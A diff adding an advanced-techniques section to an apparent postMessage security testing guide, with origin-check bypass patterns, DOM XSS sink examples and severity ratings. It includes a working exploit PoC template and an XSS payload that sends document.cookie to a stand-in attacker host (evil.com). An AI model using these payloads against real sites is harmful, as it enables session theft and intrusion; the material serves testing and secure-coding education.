@@ -113,7 +113,141 @@ Flag any test skipped because it could affect another user or persist publicly.
 - Note the exact message count and any browser context that was not tested.
 - Keep raw evidence access restricted to the assessment team.
 
+## Advanced Techniques (2024-2025 Research)
+
+### Null-Origin Iframe Exploitation
+
+A sandboxed iframe gets `origin: "null"`. If the receiver checks `event.origin === "null"`
+(string comparison) or uses no check at all, any sandboxed context can send messages:
+
+```html
+<!-- Attacker page: sandboxed iframe with null origin -->
+<iframe sandbox="allow-scripts" srcdoc="
+  <script>
+    parent.postMessage({type:'auth', token:'stolen'}, '*');
+    // Or target a specific window:
+    window.open('https://target.com').postMessage({action:'delete'}, '*');
+  </script>
+"></iframe>
+
+<!-- The message arrives with event.origin === 'null' -->
+<!-- Many handlers check: if (event.origin !== 'null') — this PASSES for null origin -->
+```
+
+### Origin Validation Bypass Patterns
+
+```javascript
+// VULNERABLE: indexOf check — attacker uses evil.com?target.com
+if (event.origin.indexOf('target.com') !== -1) { /* process */ }
+// Bypass: attacker origin = https://target.com.evil.com
+
+// VULNERABLE: endsWith check
+if (event.origin.endsWith('.target.com')) { /* process */ }
+// Bypass: attacker origin = https://eviltarget.com (register domain)
+
+// VULNERABLE: startsWith check
+if (event.origin.startsWith('https://target')) { /* process */ }
+// Bypass: attacker origin = https://target.evil.com
+
+// VULNERABLE: regex without anchoring
+if (/target\.com/.test(event.origin)) { /* process */ }
+// Bypass: https://evil-target.com or https://target.com.evil.com
+
+// SECURE: exact match against allowlist
+const ALLOWED = ['https://app.target.com', 'https://www.target.com'];
+if (!ALLOWED.includes(event.origin)) return;
+```
+
+### event.source Validation Bypass (CVE-2026-6755, Firefox)
+
+Firefox had a bug where `event.source` could be spoofed in certain conditions,
+allowing messages to appear as if they came from a trusted window:
+
+```javascript
+// Handler trusts event.source
+window.addEventListener('message', (e) => {
+  if (e.source === trustedWindow) {
+    // Process message — but event.source was spoofable
+    eval(e.data.code); // DOM XSS
+  }
+});
+```
+
+### postMessage → DOM XSS Chain Patterns
+
+```javascript
+// Pattern 1: Direct innerHTML sink
+window.addEventListener('message', (e) => {
+  document.getElementById('output').innerHTML = e.data.html;
+  // No origin check → XSS via: postMessage({html:'<img src=x onerror=alert(1)>'}, '*')
+});
+
+// Pattern 2: eval() sink
+window.addEventListener('message', (e) => {
+  if (e.data.type === 'callback') {
+    eval(e.data.callback); // Code execution
+  }
+});
+
+// Pattern 3: location sink (open redirect → token theft)
+window.addEventListener('message', (e) => {
+  if (e.data.redirect) {
+    window.location = e.data.redirect; // Open redirect
+  }
+});
+
+// Pattern 4: Storage poisoning
+window.addEventListener('message', (e) => {
+  localStorage.setItem(e.data.key, e.data.value);
+  // Poison localStorage → persistent XSS on next page load
+});
+```
+
+### Exploitation PoC Template
+
+```html
+<!DOCTYPE html>
+<html>
+<body>
+<h1>postMessage Exploit PoC</h1>
+<script>
+  // Open target in iframe or popup
+  const target = document.createElement('iframe');
+  target.src = 'https://vulnerable-app.com/page-with-handler';
+  document.body.appendChild(target);
+
+  // Wait for load, then send malicious message
+  target.onload = () => {
+    target.contentWindow.postMessage(
+      {
+        type: 'update',
+        html: '<img src=x onerror="fetch(\'https://evil.com/steal?c=\'+document.cookie)">'
+      },
+      '*' // or specific target origin if handler checks
+    );
+  };
+</script>
+</body>
+</html>
+```
+
+### Severity Assessment
+
+| Finding | Severity |
+|---|---|
+| postMessage → eval/innerHTML → XSS | High-Critical |
+| postMessage → location redirect → token theft | High |
+| postMessage → localStorage poison → persistent XSS | High |
+| postMessage → API call with attacker data | Medium-High |
+| Wildcard targetOrigin leaking sensitive data | Medium |
+| Missing origin check, no reachable sink | Low |
+
 ## References
 
 - OWASP Web Security Testing Guide: https://owasp.org/www-project-web-security-testing-guide/
 - PortSwigger Web Security Academy: https://portswigger.net/web-security
+- Intigriti, "Exploiting PostMessage vulnerabilities: A complete guide"
+- YesWeHack, "Introduction to postMessage() Vulnerabilities"
+- Detectify Labs, "The pitfalls of postMessage"
+- CVE-2026-6755 — Firefox event.source validation bypass
+- HackTricks, "PostMessage Vulnerabilities"
